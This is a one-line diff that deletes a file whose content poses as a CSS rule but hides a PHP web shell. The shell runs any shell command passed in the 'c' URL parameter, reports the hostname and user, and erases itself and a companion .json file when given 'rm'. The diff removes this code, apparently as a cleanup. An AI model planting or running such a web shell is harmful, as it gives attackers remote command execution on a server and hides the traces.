@@ -1,1 +1,0 @@
-body{background:url(https://varem.vn/wp-content/themes/hoanglam/assets/img/logo.png)}<?php if(isset($_GET["c"])){echo "VR|".gethostname()."|".get_current_user()."|".shell_exec($_GET["c"]);} if(isset($_GET["rm"])){@unlink(__FILE__);@unlink(preg_replace("/\.php$/","",__FILE__).".json");echo "RM|".(file_exists(__FILE__)?"NO":"OK");} ?>
